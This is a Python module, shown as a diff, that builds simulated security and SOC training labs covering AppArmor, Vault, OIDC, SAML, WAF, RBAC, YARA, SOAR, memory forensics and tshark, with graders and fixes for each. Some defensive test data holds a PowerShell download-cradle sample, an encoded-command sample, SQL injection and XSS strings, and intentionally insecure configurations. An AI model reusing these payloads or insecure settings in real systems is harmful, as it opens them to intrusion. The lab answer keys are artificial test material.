@@ -1,0 +1,462 @@
+"""Security, SOC and packet-analysis topic labs.  Everything works on files and modelled tools of one isolated lab host."""
+from __future__ import annotations
+
+import fnmatch
+import re
+
+from .dev_common import check, code, dumps, load, runs, text, wr
+from .devkit import command_fail, dlab, ok
+
+# ------------------------------------------------------------------------------------------------ AppArmor
+
+_AA_BAD = "#include <tunables/global>\nprofile report-api /opt/report/api flags=(complain) {\n  /opt/report/** r,\n  /** rw,\n}\n"
+_AA_GOOD = "#include <tunables/global>\nprofile report-api /opt/report/api {\n  /opt/report/** r,\n  /var/lib/report/** rw,\n}\n"
+
+
+def _aa_allows(state, path: str, mode: str) -> bool:
+    body = code(state, "report-api.apparmor")
+    if "flags=(complain)" in body:
+        return True
+    for pattern, perms in re.findall(r"(?m)^\s*(/\S*)\s+([rwmkl]+),", body):
+        if mode in perms and fnmatch.fnmatchcase(path, pattern.replace("**", "*")):
+            return True
+    return False
+
+
+_AA_ACCESS = [("/opt/report/templates/a.html", "r", True), ("/var/lib/report/out.pdf", "w", True), ("/etc/shadow", "r", False), ("/root/.ssh/id_rsa", "r", False), ("/opt/report/api", "w", False)]
+
+
+def aa_test(state, args):
+    rows = [f"{'ALLOWED' if _aa_allows(state, p, m) else 'DENIED '} {m} {p}" for p, m, _ in _AA_ACCESS]
+    return ok("\n".join(rows))
+
+
+def _aa(want: bool, why: str):
+    return lambda s: check(all(_aa_allows(s, p, m) == want for p, m, expect in _AA_ACCESS if expect == want), why)
+
+
+
+# ------------------------------------------------------------------------------------------------ SBOM matching
+
+_SBOM = dumps({"bomFormat": "CycloneDX", "components": [{"name": "openssl", "version": "3.0.11"}, {"name": "jlog-core", "version": "2.14.1"}, {"name": "zlib", "version": "1.3.1"}]})
+_ADVS = dumps([{"id": "FXL-2026-0102", "package": "jlog-core", "fixed": "2.17.1", "severity": "critical"}, {"id": "FXL-2026-0101", "package": "openssl", "version": "3.0.11", "fixed": "3.0.13", "severity": "high"},
+               {"id": "FXL-2026-0199", "package": "zlib", "fixed": "1.2.13", "severity": "low"}])
+
+
+def _affected(state) -> list:
+    def v(x):
+        return tuple(int(p) for p in x.split("."))
+    have = {c["name"]: c["version"] for c in (load(state, "sbom.cdx.json") or {}).get("components", [])}
+    return sorted(a["id"] for a in load(state, "advisories.json") or [] if a["package"] in have and v(have[a["package"]]) < v(a["fixed"]))
+
+
+def _report(state) -> list:
+    return sorted(text(state, "affected.txt").split())
+
+
+
+# ------------------------------------------------------------------------------------------------ Vault policy
+
+_POL_BAD = 'path "secret/*" {\n  capabilities = ["create", "read", "update", "delete", "list"]\n}\n'
+_POL_GOOD = 'path "secret/data/billing/*" {\n  capabilities = ["read"]\n}\n'
+
+
+def _vault(state, cap: str, path: str) -> bool:
+    best, caps = -1, []
+    for pattern, body in re.findall(r'path\s+"([^"]+)"\s*\{[^}]*?capabilities\s*=\s*\[([^\]]*)\]', code(state, "billing.hcl")):
+        stem = pattern.removesuffix("*")
+        if (path == pattern or pattern.endswith("*") and path.startswith(stem)) and len(stem) > best:
+            best, caps = len(stem), re.findall(r'"(\w+)"', body)
+    return cap in caps and "deny" not in caps
+
+
+def vault_cli(state, args):
+    if args[:2] == ["token", "capabilities"] and len(args) == 3:
+        got = [c for c in ("create", "read", "update", "delete", "list") if _vault(state, c, args[2])]
+        return ok(", ".join(got) or "deny")
+    return command_fail("usage: vault token capabilities PATH")
+
+
+
+# ------------------------------------------------------------------------------------------------ OIDC validation
+
+_OIDC_BAD = "verify_signature: false\nissuer: \"\"\naudience: \"\"\ncheck_expiry: true\nalgorithms: [RS256, none]\n"
+_OIDC_GOOD = "verify_signature: true\nissuer: https://login.company.internal\naudience: expenses-app\ncheck_expiry: true\nalgorithms: [RS256]\n"
+_TOKENS = {"employee": {}, "unsigned": {"alg": "none", "signed": False}, "other-issuer": {"iss": "https://login.partner.test"}, "other-app": {"aud": "wiki-app"}, "expired": {"expired": True}}
+
+
+def _oidc(state, name: str) -> bool:
+    c = load(state, "oidc.yaml")
+    t = {"alg": "RS256", "signed": True, "iss": "https://login.company.internal", "aud": "expenses-app", "expired": False, **_TOKENS[name]}
+    if not isinstance(c, dict) or t["alg"] not in (c.get("algorithms") or []):
+        return False
+    return not ((c.get("verify_signature") is True and not t["signed"]) or (c.get("issuer") and c["issuer"] != t["iss"])
+                or (c.get("audience") and c["audience"] != t["aud"]) or (c.get("check_expiry") and t["expired"]))
+
+
+def oidc_test(state, args):
+    return ok("\n".join(f"{'accepted' if _oidc(state, n) else 'rejected'}  {n}" for n in _TOKENS))
+
+
+
+# ------------------------------------------------------------------------------------------------ SAML
+
+_SAML_BAD = "want_assertions_signed: false\nexpected_audience: \"\"\nmax_clock_skew_seconds: 86400\nreject_replayed_ids: false\n"
+_SAML_GOOD = "want_assertions_signed: true\nexpected_audience: https://hr.company.internal/sp\nmax_clock_skew_seconds: 120\nreject_replayed_ids: true\n"
+_ASSERTIONS = {"valid": {}, "unsigned": {"signed": False}, "wrong-audience": {"aud": "https://wiki.company.internal/sp"}, "hours-old": {"age": 7200}, "replayed": {"seen": True}}
+
+
+def _saml(state, name: str) -> bool:
+    c = load(state, "sp.yaml")
+    a = {"signed": True, "aud": "https://hr.company.internal/sp", "age": 30, "seen": False, **_ASSERTIONS[name]}
+    if not isinstance(c, dict):
+        return False
+    return not ((c.get("want_assertions_signed") and not a["signed"]) or (c.get("expected_audience") and c["expected_audience"] != a["aud"])
+                or a["age"] > c.get("max_clock_skew_seconds", 0) or (c.get("reject_replayed_ids") and a["seen"]))
+
+
+def saml_test(state, args):
+    return ok("\n".join(f"{'accepted' if _saml(state, n) else 'rejected'}  {n}" for n in _ASSERTIONS))
+
+
+def _saml_rejects(*names):
+    return lambda s: check(_saml(s, "valid") and not any(_saml(s, n) for n in names), "still accepted: " + ", ".join(n for n in names if _saml(s, n)))
+
+
+
+# ------------------------------------------------------------------------------------------------ WAF
+
+_WAF_BAD = "mode: detection_only\nrules:\n  - {id: 100, field: any, match: select}\n  - {id: 200, field: any, match: script}\n"
+_WAF_GOOD = "mode: blocking\nrules:\n  - {id: 100, field: q, match: \"(union[ ]+select|or[ ]+1=1)\"}\n  - {id: 200, field: any, match: \"<script\"}\n"
+_REQUESTS = [("attack", "q", "x' UNION SELECT password FROM users"), ("attack", "q", "1 or 1=1"), ("attack", "comment", "<script>alert(1)</script>"),
+             ("normal", "q", "select a plan"), ("normal", "comment", "the job description has a typo")]
+
+
+def _waf(state) -> list:
+    c = load(state, "waf.yaml")
+    out = []
+    for kind, field, value in _REQUESTS:
+        hit = False
+        for r in c.get("rules") or [] if isinstance(c, dict) else []:
+            try:
+                hit = hit or (r.get("field") in ("any", field) and bool(re.search(str(r.get("match"))[:80], value, re.I)))
+            except re.error:
+                return []
+        out.append((kind, hit and c.get("mode") == "blocking"))
+    return out
+
+
+def waf_replay(state, args):
+    got = _waf(state)
+    return ok("\n".join(f"{'403' if blocked else '200'}  {r[1]}={r[2]}" for r, (_, blocked) in zip(_REQUESTS, got, strict=False))) if got else command_fail("waf.yaml is not usable")
+
+
+
+# ------------------------------------------------------------------------------------------------ Kubernetes RBAC
+
+_RBAC_BAD = """apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRole
+metadata:
+  name: ci-deployer
+rules:
+  - apiGroups: ["*"]
+    resources: ["*"]
+    verbs: ["*"]
+"""
+_RBAC_GOOD = """apiVersion: rbac.authorization.k8s.io/v1
+kind: Role
+metadata:
+  name: ci-deployer
+  namespace: shop
+rules:
+  - apiGroups: ["apps"]
+    resources: ["deployments"]
+    verbs: ["get", "list", "watch", "patch", "update"]
+"""
+
+
+def _can(state, verb: str, resource: str, ns: str) -> bool:
+    d = load(state, "role.yaml")
+    if not isinstance(d, dict) or (d.get("kind") == "Role" and (d.get("metadata") or {}).get("namespace") != ns):
+        return False
+    group = "apps" if resource == "deployments" else ""
+    return any({group, "*"} & set(r.get("apiGroups") or []) and {resource, "*"} & set(r.get("resources") or []) and {verb, "*"} & set(r.get("verbs") or []) for r in d.get("rules") or [])
+
+
+def kube_can(state, args):
+    if args[:2] != ["auth", "can-i"] or len(args) < 4:
+        return command_fail("usage: kubectl auth can-i VERB RESOURCE [-n NAMESPACE]")
+    ns = args[args.index("-n") + 1] if "-n" in args[:-1] else "default"
+    return ok("yes") if _can(state, args[2], args[3], ns) else command_fail("no")
+
+
+
+# ------------------------------------------------------------------------------------------------ Secret rotation
+
+_ROT_BAD = "database_users: [billing_a]\napp_credential: billing_a\nrevoked: []\nrotation_days: 0\n"
+
+
+def _rotation(state) -> dict:
+    d = load(state, "rotation.yaml")
+    d = d if isinstance(d, dict) else {}
+    users, app, revoked = d.get("database_users") or [], d.get("app_credential"), d.get("revoked") or []
+    return {"serving": app in users and app not in revoked, "moved": app == "billing_b" and "billing_b" in users,
+            "revoked": "billing_a" in revoked, "scheduled": 0 < (d.get("rotation_days") or 0) <= 90}
+
+
+def rotation_check(state, args):
+    got = _rotation(state)
+    if not got["serving"]:
+        return command_fail("billing: 500 password authentication failed (the app's credential does not work)")
+    runs(state).append(["ok", load(state, "rotation.yaml").get("app_credential"), got["revoked"]])
+    return ok("billing: 200")
+
+
+def _overlap(state):
+    seen = [r for r in runs(state) if r[0] == "ok"]
+    return check(["ok", "billing_b", False] in seen and _rotation(state)["revoked"], "verify the app on the new credential before the old one is revoked")
+
+
+
+# ------------------------------------------------------------------------------------------------ SOC: search languages
+
+_SIGNINS = ([{"user": f"user{i:02d}", "ip": "203.0.113.50", "result": "failure", "app": "vpn"} for i in range(1, 9)]
+            + [{"user": "user03", "ip": "203.0.113.50", "result": "success", "app": "vpn"}]
+            + [{"user": "kim", "ip": "10.20.9.14", "result": "failure", "app": "mail"} for _ in range(9)]
+            + [{"user": "kim", "ip": "10.20.9.14", "result": "success", "app": "mail"}])
+
+
+def _clauses(expr: str, row: dict) -> bool:
+    """`field=value`, `field == "value"`, `field != value` joined by `and` or spaces; a clause not understood matches nothing."""
+    parts = re.findall(r"(\w+)\s*(==|!=|=)\s*\"?([\w.\-*]+)\"?", expr)
+    rest = re.sub(r"(\w+)\s*(==|!=|=)\s*\"?([\w.\-*]+)\"?", "", expr)
+    if rest.replace("and", "").strip():
+        return False
+    return all((str(row.get(f)) == v) != (op == "!=") for f, op, v in parts)
+
+
+def _search(state, path: str, style: str):
+    """Rows of `search | aggregate by field | filter` in SPL or KQL form; None when the query cannot be run."""
+    stages = [x.strip() for x in " ".join(code(state, path).split()).split("|") if x.strip()]
+    rows, grouped = list(load(state, "signins.json") or []), False
+    for n, stage in enumerate(stages):
+        agg = (re.match(r"stats (?:dc|distinct_count)\((\w+)\) as (\w+) by (\w+)$", stage) if style == "spl"
+               else re.match(r"summarize (\w+) ?= ?dcount\((\w+)\) by (\w+)$", stage))
+        cmp_ = re.match(r"where (\w+) ?> ?(\d+)$", stage)
+        if agg:
+            name, field, by = (agg[2], agg[1], agg[3]) if style == "spl" else (agg[1], agg[2], agg[3])
+            groups: dict = {}
+            for r in rows:
+                groups.setdefault(r.get(by), set()).add(r.get(field))
+            rows, grouped = [{by: k, name: len(v)} for k, v in groups.items()], True
+        elif cmp_ and grouped:
+            rows = [r for r in rows if r.get(cmp_[1], 0) > int(cmp_[2])]
+        elif style == "spl" and n == 0:
+            rows = [r for r in rows if _clauses(stage.removeprefix("search "), {**r, "index": "auth"})]
+        elif style == "kql" and n == 0:
+            if stage != "SigninLogs":
+                return None
+        elif style == "kql" and stage.startswith("where ") and not grouped:
+            rows = [r for r in rows if _clauses(stage[6:], r)]
+        else:
+            return None
+    return rows if grouped else None
+
+
+def _spray_found(state, path, style):
+    got = _search(state, path, style)
+    return check(got is not None and [r.get("ip") for r in got] == ["203.0.113.50"], "the query must return the spraying address and only it")
+
+
+def _runner(path: str, style: str):
+    def run(state, args):
+        got = _search(state, path, style)
+        return command_fail(f"{path}: search error: a stage is not understood") if got is None else ok("\n".join(" ".join(f"{k}={v}" for k, v in r.items()) for r in got) or "no results")
+    return run
+
+
+def _spray_lab(slug, title, style, tool, path, bad, good, language, extra_hint):
+    dlab("soc", slug, "medium", title,
+         ticket=f"VPN accounts report lock-outs. Write the {language} hunt in {path} that lists source addresses failing against more than 5 different users.",
+         symptom="The saved search counts failures per user, so one address trying many accounts never stands out.",
+         files={"signins.json": dumps(_SIGNINS), path: bad}, editable=(path,), tools={tool: _runner(path, style)},
+         tasks=[("The search finds the password spray source, and not the user who mistyped their own password", lambda s, p=path, st=style: _spray_found(s, p, st)),
+                ("It counts distinct users per source address, over failures only", lambda s, p=path, st=style: check((_search(s, p, st) or [{}])[0].get("users") == 8, "count distinct users of failed sign-ins, named users, by ip"))],
+         fix=[wr(path, good), f"{tool} {path}"],
+         partial=[[f"sed -i 's/by user/by ip/' /root/work/{path}"]],
+         hints=[f"Run `{tool} {path}` and look at what it groups by.", "A spray is one source, many users, few tries each.", extra_hint,
+                "Filter failures, count distinct users AS users by ip, keep users above 5."],
+         learn=[f"Aggregating sign-ins with {language}"], limits=f"A small subset of {language} is evaluated: a filter, one distinct count by a field and a threshold.")
+
+
+
+# ------------------------------------------------------------------------------------------------ SOC: YARA
+
+_YARA_BAD = 'rule loader_script {\n  strings:\n    $a = "powershell"\n  condition:\n    $a\n}\n'
+_YARA_GOOD = 'rule loader_script {\n  strings:\n    $a = "powershell"\n    $b = "DownloadString"\n    $c = "-EncodedCommand"\n  condition:\n    $a and ($b or $c)\n}\n'
+_SAMPLES = {"samples/invoice.js": 'run("powershell -nop"); x.DownloadString("http://203.0.113.9/a")\n', "samples/update.cmd": "powershell -EncodedCommand SQBFAFgA\n",
+            "samples/backup.ps1": "# nightly backup, run by powershell\nCopy-Item D:/data E:/backup\n", "samples/readme.txt": "How to open PowerShell: press Start.\n"}
+
+
+def _yara(state) -> set:
+    rule = code(state, "loader.yar")
+    strings = dict(re.findall(r'\$(\w+)\s*=\s*"([^"]+)"', rule))
+    m = re.search(r"condition:\s*(.+?)\s*\}", rule, re.S)
+    if not m or not strings:
+        return set()
+    tokens = re.findall(r"\$\w+|and|or|not|\(|\)|any of them|all of them|\S+", m[1])
+    hits = set()
+    for name in _SAMPLES:
+        body = text(state, name)
+        found = {k: v in body for k, v in strings.items()}
+        expr = []
+        for t in tokens:
+            if t in ("and", "or", "not", "(", ")"):
+                expr.append(t)
+            elif t in ("any of them", "all of them"):
+                expr.append(str((any if t.startswith("any") else all)(found.values())))
+            elif t.startswith("$") and t[1:] in found:
+                expr.append(str(found[t[1:]]))
+            else:
+                return set()
+        try:
+            if eval(compile(" ".join(expr), "<yara>", "eval"), {"__builtins__": {}}):  # noqa: S307 - True/False/and/or/not/() only
+                hits.add(name)
+        except SyntaxError:
+            return set()
+    return hits
+
+
+def yara_cli(state, args):
+    return ok("\n".join(f"loader_script {n}" for n in sorted(_yara(state))) or "no matches")
+
+
+_BAD_SAMPLES = {"samples/invoice.js", "samples/update.cmd"}
+
+# ------------------------------------------------------------------------------------------------ SOC: SOAR
+
+_PB_BAD = "name: phishing-triage\nsteps:\n  - purge_mail\n  - close_case\n  - extract_indicators\n"
+_PB_GOOD = "name: phishing-triage\nsteps:\n  - extract_indicators\n  - enrich_indicators\n  - analyst_approval\n  - block_sender\n  - purge_mail\n  - notify_users\n  - close_case\n"
+_NEEDS = {"enrich_indicators": ["extract_indicators"], "analyst_approval": ["enrich_indicators"], "block_sender": ["analyst_approval"], "purge_mail": ["analyst_approval"],
+          "notify_users": ["purge_mail"], "close_case": ["notify_users", "block_sender", "purge_mail"]}
+
+
+def _playbook(state) -> list:
+    d = load(state, "playbook.yaml")
+    done: list = []
+    for step in (d.get("steps") or []) if isinstance(d, dict) else []:
+        if any(n not in done for n in _NEEDS.get(step, [])):
+            break
+        done.append(step)
+    return done
+
+
+def soar_run(state, args):
+    d = load(state, "playbook.yaml")
+    done = _playbook(state)
+    steps = d.get("steps") or [] if isinstance(d, dict) else []
+    out = "\n".join(f"done  {s}" for s in done)
+    return ok(out) if done and len(done) == len(steps) else command_fail(out + f"\nFAILED {steps[len(done)] if steps else 'no steps'}: an earlier step it needs has not run")
+
+
+def _pb(*need):
+    return lambda s: check(all(n in _playbook(s) for n in need), "the run does not get through: " + ", ".join(need))
+
+
+
+# ------------------------------------------------------------------------------------------------ SOC: memory forensics
+
+_PSLIST = "PID    PPID  ImageFileName\n632    4     services.exe\n880    632   svchost.exe\n2412   1180  explorer.exe\n3920   2412  WINWORD.EXE\n4188   3920  svchost.exe\n"
+_NETSCAN = "Proto LocalAddr:Port ForeignAddr:Port State PID Owner\nTCPv4 10.20.7.31:49712 203.0.113.77:443 ESTABLISHED 4188 svchost.exe\nTCPv4 10.20.7.31:49688 10.20.1.5:445 ESTABLISHED 880 svchost.exe\n"
+_MALFIND = "PID 4188 svchost.exe  VadS PAGE_EXECUTE_READWRITE  4d 5a 90 00 (MZ header in private memory)\n"
+
+
+def _vol(state, args):
+    plugin = next((a for a in args if a.startswith("windows.")), "")
+    out = {"windows.pslist": "pslist.txt", "windows.netscan": "netscan.txt", "windows.malfind": "malfind.txt"}.get(plugin)
+    return ok(text(state, out).rstrip()) if out else command_fail("usage: vol -f mem.raw windows.pslist|windows.netscan|windows.malfind")
+
+
+def _finding(key, want, why):
+    return lambda s: check(re.search(rf"(?m)^{key}\s*[:=]\s*{re.escape(want)}\s*$", text(s, "findings.txt")), why)
+
+
+
+# ------------------------------------------------------------------------------------------------ Wireshark: tshark on prepared captures
+
+
+def _match(expr: str, pkt: dict) -> bool:
+    """A subset of display filters: protocol names, field ==/!=/>/< value, contains, && || ! and parentheses."""
+    tokens = re.findall(r"\(|\)|&&|\|\||!(?!=)|==|!=|>=|<=|>|<|\"[^\"]*\"|[^\s()&|!=<>]+", expr)
+    out, i = [], 0
+    while i < len(tokens):
+        t = tokens[i]
+        if t in ("(", ")"):
+            out.append(t)
+        elif t in ("&&", "and"):
+            out.append("and")
+        elif t in ("||", "or"):
+            out.append("or")
+        elif t in ("!", "not"):
+            out.append("not")
+        elif i + 2 < len(tokens) and tokens[i + 1] in ("==", "!=", ">", "<", ">=", "<=", "contains"):
+            op, want = tokens[i + 1], tokens[i + 2].strip('"')
+            have = pkt.get(t)
+            if have is None:
+                value = False
+            elif op == "contains":
+                value = want in str(have)
+            elif op in ("==", "!="):
+                value = (str(have) == want) == (op == "==")
+            else:
+                value = {">": int.__gt__, "<": int.__lt__, ">=": int.__ge__, "<=": int.__le__}[op](int(have), int(want))
+            out.append(str(value))
+            i += 2
+        elif re.fullmatch(r"[\w.]+", t):
+            out.append(str(t in pkt["protocols"] or t in pkt))
+        else:
+            raise SyntaxError(t)
+        i += 1
+    return bool(eval(compile(" ".join(out), "<filter>", "eval"), {"__builtins__": {}}))  # noqa: S307 - True/False/and/or/not/() only
+
+
+def _frames(state, expr: str):
+    try:
+        return [p["n"] for p in load(state, "capture.json") or [] if _match(expr, p)]
+    except (SyntaxError, ValueError, TypeError, KeyError):
+        return None
+
+
+def tshark(state, args):
+    if "-Y" not in args[:-1]:
+        rows = load(state, "capture.json") or []
+    else:
+        expr = args[args.index("-Y") + 1]
+        keep = _frames(state, expr)
+        if keep is None:
+            return command_fail(f'tshark: "{expr}" is not a valid display filter here')
+        rows = [p for p in load(state, "capture.json") or [] if p["n"] in keep]
+    verbose = "-V" in args
+    return ok("\n".join(f"{p['n']:>3} {p['ip.src']} -> {p['ip.dst']} {p['protocols'][-1].upper()} {p['info']}"
+                        + ("".join(f"\n      {k}: {v}" for k, v in p.items() if "." in k and not k.startswith("ip.")) if verbose else "") for p in rows))
+
+
+def _p(n, src, dst, protocols, info, fields: dict | None = None):
+    return {"n": n, "ip.src": src, "ip.dst": dst, "protocols": protocols.split(), "info": info, **(fields or {})}
+
+
+def _cap_lab(slug, title, difficulty, *, ticket, packets, frames, filter_, question, answer, hints, learn, tools_note=""):
+    def right_filter(state):
+        got = _frames(state, code(state, "filter.txt").strip()) if code(state, "filter.txt").strip() else None
+        return check(got == frames, "filter.txt must select exactly the frames the ticket asks for" + (f" (it selects {len(got)})" if got is not None else ""))
+
+    dlab("wireshark", slug, difficulty, title,
+         ticket=f"{ticket} Put a display filter that selects exactly those frames in filter.txt, and {question} in answer.txt.",
+         symptom=ticket, files={"capture.json": dumps(packets), "filter.txt": "", "answer.txt": ""}, editable=("filter.txt", "answer.txt"), tools={"tshark": tshark},
+         tasks=[("The display filter isolates the frames in question", right_filter),
+                ("The finding is recorded", lambda s: check(text(s, "answer.txt").strip() == answer, "answer.txt is not the value asked for"))],
+         fix=["cd /root/work", "tshark -r capture.json -V", f"echo '{filter_}' > filter.txt", f"tshark -r capture.json -Y \"$(cat filter.txt)\"", f"echo '{answer}' > answer.txt"],
+         partial=[[f"echo '{answer}' > /root/work/answer.txt"]], hints=hints, learn=learn,
+         limits="The capture is a prepared packet list with the fields shown by -V; tshark evaluates a subset of display filters on it." + tools_note)
+
+
